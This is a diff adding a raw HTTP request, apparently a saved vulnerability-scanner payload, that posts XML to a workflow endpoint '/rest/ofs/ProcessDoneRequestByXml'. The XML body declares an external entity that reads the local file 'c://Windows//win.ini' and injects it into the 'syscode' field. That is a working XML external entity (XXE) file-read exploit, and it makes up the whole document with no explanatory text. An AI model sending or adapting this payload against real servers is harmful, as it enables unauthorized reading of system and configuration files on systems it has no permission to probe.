@@ -1,0 +1,26 @@
+POST /rest/ofs/ProcessDoneRequestByXml HTTP/1.1
+Host: 
+Content-Type: application/xml
+Content-Length: 569
+User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/71.0.3578.98 Safari/537.36 skyeye-scanner
+Cookie: JSESSIONID=1596D16691A3C7B7587E2064A18BC201; ASP.NET_SessionId=phs2t2yisvhzjfbfiqkaprxp; show_vpn=0
+Accept-Encoding: gzip
+
+<?xml version='1.0' encoding='UTF-8'?>
+<!DOCTYPE foo [
+<!ENTITY test SYSTEM "file:///c://Windows//win.ini">
+]>
+<OtherFlowData>
+  <syscode>&test;</syscode>
+  <flovid>2</flovid>
+  <reauestname>标题名称TEST</reauestname>
+  <sworkf1owname>流程类型测试用</sworkf1owname>
+  <nodename>节点名称</nodename>
+  <pcur1>/test.jsp</pcur1>
+  <appurl></appurl>
+  <viewtype>1</viewtype>
+  <creator>ofs01</creator>
+  <createdatetime>2018-01-20 01:43:43</createdatetime>
+  <receiver>ofs02</receiver>
+  <receivedatetime>2024-01-20 01:43:43</receivedatetime>
+</OtherFlowData>
